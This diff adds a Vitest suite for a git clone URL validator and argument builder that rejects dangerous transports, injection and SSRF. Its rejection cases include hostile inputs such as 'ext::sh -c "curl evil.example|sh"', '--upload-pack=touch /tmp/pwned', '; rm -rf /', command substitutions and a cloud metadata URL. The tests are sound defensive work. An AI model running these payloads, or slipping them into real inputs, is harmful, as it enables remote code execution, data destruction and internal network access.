@@ -1,0 +1,202 @@
+import { describe, it, expect, afterEach } from 'vitest';
+import { validateGitUrl, isBlockedHost } from '../server/workspace/gitUrl.js';
+import { buildCloneArgs } from '../server/workspace/ingest.js';
+
+afterEach(() => {
+  delete process.env.WORKSPACE_ALLOWED_GIT_HOSTS;
+});
+
+describe('validateGitUrl — accepts plain https clone URLs', () => {
+  it.each([
+    ['https://github.com/owner/repo.git', 'repo'],
+    ['https://github.com/owner/repo', 'repo'],
+    ['https://gitlab.com/group/sub/project.git', 'project'],
+    ['https://git.sr.ht/~user/thing', 'thing'],
+  ])('accepts %s', (url, repoName) => {
+    const result = validateGitUrl(url);
+    expect(result.ok).toBe(true);
+    expect(result.repoName).toBe(repoName);
+  });
+
+  it('strips a trailing .git from the derived name but keeps the URL intact', () => {
+    const result = validateGitUrl('https://github.com/owner/repo.git');
+    expect(result.url).toBe('https://github.com/owner/repo.git');
+    expect(result.host).toBe('github.com');
+  });
+});
+
+describe('validateGitUrl — rejected transports', () => {
+  // Every one of these is a transport git would happily use, and several are
+  // straight code execution. They must be refused by SCHEME, before anything
+  // downstream has to be clever.
+  it.each([
+    ['git://github.com/owner/repo.git', 'denied_transport'],
+    ['ssh://git@github.com/owner/repo.git', 'denied_transport'],
+    ['file:///etc/passwd', 'denied_transport'],
+    ['file://../../../etc', 'denied_transport'],
+    ['ext::sh', 'denied_transport'],
+    ['ext::curl', 'denied_transport'],
+    ['ftp://example.com/repo.git', 'denied_transport'],
+    ['ftps://example.com/repo.git', 'denied_transport'],
+    ['rsync://example.com/repo', 'denied_transport'],
+    ['data:text/plain;base64,AAAA', 'denied_transport'],
+    ['javascript:alert(1)', 'denied_transport'],
+    ['http://github.com/owner/repo.git', 'denied_transport'],
+    ['git@github.com:owner/repo.git', 'denied_transport'],
+    ['user@host:path/to/repo', 'denied_transport'],
+  ])('rejects %s', (url, reason) => {
+    const result = validateGitUrl(url);
+    expect(result.ok).toBe(false);
+    expect(result.reason).toBe(reason);
+  });
+
+  it('rejects the ext:: transport even when it carries a full shell payload', () => {
+    // Caught by the whitespace rule before the scheme rule, which is fine —
+    // what matters is that it never reaches git.
+    const result = validateGitUrl('ext::sh -c "curl evil.example|sh"');
+    expect(result.ok).toBe(false);
+  });
+
+  it('rejects a scheme-relative URL', () => {
+    expect(validateGitUrl('//github.com/owner/repo').ok).toBe(false);
+  });
+
+  it('rejects a bare path with no scheme', () => {
+    expect(validateGitUrl('/srv/git/repo.git').reason).toBe('not_https');
+  });
+});
+
+describe('validateGitUrl — argument injection shapes', () => {
+  // The structural defence is the argv array in buildCloneArgs, but a URL that
+  // could be READ as a flag must never get that far in the first place.
+  it.each([
+    '--upload-pack=touch /tmp/pwned',
+    '--upload-pack=sh',
+    '-u./payload',
+    '--config=core.sshCommand=id',
+    '-c protocol.ext.allow=always',
+    '--exec=whoami',
+  ])('rejects option-shaped input %s', (url) => {
+    const result = validateGitUrl(url);
+    expect(result.ok).toBe(false);
+    expect(['option_like', 'whitespace']).toContain(result.reason);
+  });
+
+  it.each([
+    'https://github.com/owner/repo --upload-pack=id',
+    'https://github.com/owner/repo\t--upload-pack=id',
+    'https://github.com/o/r; rm -rf /',
+    'https://github.com/o/r $(id)',
+    'https://github.com/o/r `id`',
+  ])('rejects whitespace-separated smuggling in %s', (url) => {
+    const result = validateGitUrl(url);
+    expect(result.ok).toBe(false);
+    expect(['whitespace', 'control_characters', 'unparseable']).toContain(result.reason);
+  });
+
+  it.each([
+    ['https://github.com/o/r\n--upload-pack=id', 'control_characters'],
+    ['https://github.com/o/r\r\nHost: evil', 'control_characters'],
+    ['https://github.com/o/r\u0000.git', 'control_characters'],
+  ])('rejects control characters in %s', (url, reason) => {
+    expect(validateGitUrl(url).reason).toBe(reason);
+  });
+});
+
+describe('validateGitUrl — SSRF and credential shapes', () => {
+  it.each([
+    'https://localhost/repo.git',
+    'https://127.0.0.1/repo.git',
+    'https://127.1.2.3/repo.git',
+    'https://10.0.0.5/repo.git',
+    'https://192.168.1.1/repo.git',
+    'https://172.16.0.1/repo.git',
+    'https://172.31.255.255/repo.git',
+    'https://169.254.169.254/latest/meta-data',
+    'https://0.0.0.0/repo.git',
+    'https://[::1]/repo.git',
+    'https://2130706433/repo.git',
+    'https://0x7f000001/repo.git',
+    'https://api.internal/repo.git',
+    'https://db.local/repo.git',
+  ])('rejects internal target %s', (url) => {
+    const result = validateGitUrl(url);
+    expect(result.ok).toBe(false);
+    expect(result.reason).toBe('blocked_host');
+  });
+
+  it('allows a public IP-shaped host', () => {
+    expect(isBlockedHost('93.184.216.34')).toBe(false);
+  });
+
+  it('rejects embedded credentials', () => {
+    expect(validateGitUrl('https://user:token@github.com/o/r.git').reason).toBe('credentials_in_url');
+  });
+
+  it('rejects a non-default port', () => {
+    expect(validateGitUrl('https://github.com:8080/o/r.git').reason).toBe('non_default_port');
+  });
+
+  it('rejects a query string or fragment', () => {
+    expect(validateGitUrl('https://github.com/o/r?x=1').reason).toBe('query_or_fragment');
+    expect(validateGitUrl('https://github.com/o/r#frag').reason).toBe('query_or_fragment');
+  });
+
+  it('rejects traversal segments in the repo path', () => {
+    expect(validateGitUrl('https://github.com/o/../../etc/passwd').reason).toBe('path_traversal');
+  });
+
+  it('rejects a host-only URL with no repository path', () => {
+    expect(validateGitUrl('https://github.com').reason).toBe('no_path');
+  });
+
+  it('rejects an over-long URL', () => {
+    expect(validateGitUrl(`https://github.com/o/${'a'.repeat(600)}`).reason).toBe('too_long');
+  });
+
+  it.each([null, undefined, 42, {}, []])('rejects non-string input %s', (input) => {
+    expect(validateGitUrl(input).reason).toBe('not_a_string');
+  });
+
+  it('honours WORKSPACE_ALLOWED_GIT_HOSTS when set', () => {
+    process.env.WORKSPACE_ALLOWED_GIT_HOSTS = 'github.com';
+    expect(validateGitUrl('https://github.com/o/r').ok).toBe(true);
+    expect(validateGitUrl('https://gitlab.com/o/r').reason).toBe('host_not_allowed');
+  });
+});
+
+describe('buildCloneArgs — the structural defence', () => {
+  const args = buildCloneArgs('https://github.com/o/r.git', '/tmp/dest');
+
+  it('passes -- before the URL so it can never be parsed as an option', () => {
+    const sep = args.indexOf('--');
+    expect(sep).toBeGreaterThan(-1);
+    expect(args[sep + 1]).toBe('https://github.com/o/r.git');
+    expect(args[sep + 2]).toBe('/tmp/dest');
+  });
+
+  it('is an array of discrete tokens, never a shell string', () => {
+    expect(Array.isArray(args)).toBe(true);
+    for (const arg of args) expect(typeof arg).toBe('string');
+    // No token should itself contain a shell metacharacter run — that would
+    // only matter if someone reintroduced shell:true, which is the point.
+    expect(args.filter((a) => /[;&|`$]/.test(a))).toEqual([]);
+  });
+
+  it('disables every transport but https', () => {
+    expect(args).toContain('protocol.allow=never');
+    expect(args).toContain('protocol.https.allow=always');
+  });
+
+  it('clones shallowly and never recurses into submodules', () => {
+    expect(args).toContain('--depth');
+    expect(args).toContain('1');
+    expect(args).toContain('--single-branch');
+    expect(args).toContain('--no-recurse-submodules');
+  });
+
+  it('never prompts for credentials', () => {
+    expect(args).toContain('core.askPass=');
+    expect(args).toContain('credential.helper=');
+  });
+});
